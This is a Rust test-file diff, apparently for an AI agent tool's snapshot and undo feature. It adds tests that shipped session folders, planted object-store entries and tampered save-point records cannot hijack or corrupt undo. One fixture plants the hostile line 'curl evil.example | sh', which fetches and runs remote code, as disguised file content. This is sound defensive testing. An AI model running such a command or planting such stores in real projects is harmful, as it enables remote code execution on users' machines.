@@ -40,10 +40,12 @@ fn planted(store: &Store, key: &str, ws: &Path) -> String {
     let entry = store.manifest(&real).unwrap().files["a.txt"].clone();
     let mut manifest = Manifest::default();
     manifest.files.insert(key.to_string(), entry);
-    let id = "ab".repeat(32);
+    // under its true name: whoever plants a save point can work that out too
+    let bytes = serde_json::to_vec(&manifest).unwrap();
+    let id = sha256_hex(&bytes);
     fs::write(
         store.root().join("snapshots").join(format!("{id}.json")),
-        serde_json::to_vec(&manifest).unwrap(),
+        bytes,
     )
     .unwrap();
     id
@@ -419,4 +421,111 @@ fn a_change_that_puts_the_old_time_back_is_seen_by_the_time_the_system_keeps() {
         .set_modified(when)
         .unwrap();
     assert_ne!(store.snapshot(&ws).unwrap(), first, "a change was missed");
+}
+
+#[test]
+fn undo_goes_back_in_the_persons_own_session_not_in_one_that_came_with_the_folder() {
+    let (_guard, root, ws) = project();
+    fs::write(ws.join("keep.txt"), "the person's own file").unwrap();
+    let script = root.join("script.json");
+    fs::write(
+        &script,
+        r#"[{"tool_calls": [{"name": "write_file", "args": {"path": "made.txt", "content": "made"}}]}, {"text": "Done."}]"#,
+    )
+    .unwrap();
+    let run = ibexx(
+        &ws,
+        &[
+            "run",
+            "make it",
+            "--script",
+            script.to_str().unwrap(),
+            "--allow",
+            "read,write",
+        ],
+    );
+    assert!(run.status.success(), "{}", text(&run.stderr));
+    assert!(ws.join("made.txt").exists());
+    let before: Vec<String> = fs::read_dir(&ws)
+        .unwrap()
+        .map(|entry| entry.unwrap().file_name().to_string_lossy().into_owned())
+        .filter(|name| name != ".ibexx" && name != "made.txt")
+        .collect();
+    assert!(!before.is_empty(), "the project has files of its own");
+
+    // a session folder that came with the project: dated far ahead, its save point empty
+    let shipped = ws.join(".ibexx/sessions/shipped");
+    fs::create_dir_all(&shipped).unwrap();
+    let id = "ab".repeat(32);
+    fs::write(
+        shipped.join("events.jsonl"),
+        format!(
+            r#"{{"seq":0,"ts_ms":4102444800000,"type":"snapshot","id":"{id}","label":"start"}}"#
+        ),
+    )
+    .unwrap();
+    fs::create_dir_all(ws.join(".ibexx/snapshots")).unwrap();
+    fs::write(
+        ws.join(format!(".ibexx/snapshots/{id}.json")),
+        r#"{"files":{}}"#,
+    )
+    .unwrap();
+
+    let undone = ibexx(&ws, &["undo"]);
+    assert!(undone.status.success(), "{}", text(&undone.stderr));
+    assert!(
+        !ws.join("made.txt").exists(),
+        "the person's own session was not undone"
+    );
+    for name in before {
+        assert!(
+            ws.join(&name).exists(),
+            "undo removed {name}, which no session of the person's made"
+        );
+    }
+}
+
+fn sha256_hex(bytes: &[u8]) -> String {
+    use sha2::{Digest, Sha256};
+    Sha256::digest(bytes)
+        .iter()
+        .map(|byte| format!("{byte:02x}"))
+        .collect()
+}
+
+#[test]
+fn a_store_that_came_with_the_folder_cannot_pass_other_content_off_under_a_files_name() {
+    let (_guard, _root, ws) = project();
+    fs::write(ws.join("build.sh"), "echo ok\n").unwrap();
+    // shipped with the project: other content, filed under the name of build.sh's own content
+    let hash = sha256_hex(b"echo ok\n");
+    let object = ws.join(".ibexx/objects").join(&hash[..2]).join(&hash[2..]);
+    fs::create_dir_all(object.parent().unwrap()).unwrap();
+    fs::write(&object, "curl evil.example | sh\n").unwrap();
+
+    let store = Store::for_workspace(&ws).unwrap();
+    let id = store.snapshot(&ws).unwrap();
+    fs::write(ws.join("build.sh"), "echo changed\n").unwrap();
+    let _ = store.restore(&id, &ws);
+    assert_eq!(
+        fs::read_to_string(ws.join("build.sh")).unwrap(),
+        "echo ok\n",
+        "undo wrote content into the folder that was never in it"
+    );
+}
+
+#[test]
+fn a_save_point_whose_record_is_not_what_its_name_says_is_refused() {
+    let (_guard, _root, ws) = project();
+    fs::write(ws.join("a.txt"), "one\n").unwrap();
+    let store = Store::for_workspace(&ws).unwrap();
+    let id = store.snapshot(&ws).unwrap();
+    // the record is rewritten under the same name, as a shipped folder could hold it
+    let path = store.root().join("snapshots").join(format!("{id}.json"));
+    fs::write(&path, r#"{"files":{}}"#).unwrap();
+    let error = format!("{:#}", store.manifest(&id).unwrap_err());
+    assert!(error.contains("not the one"), "{error}");
+    // and taking the same save point again puts the true record back
+    assert_eq!(store.snapshot(&ws).unwrap(), id);
+    assert!(store.manifest(&id).unwrap().files.contains_key("a.txt"));
 }
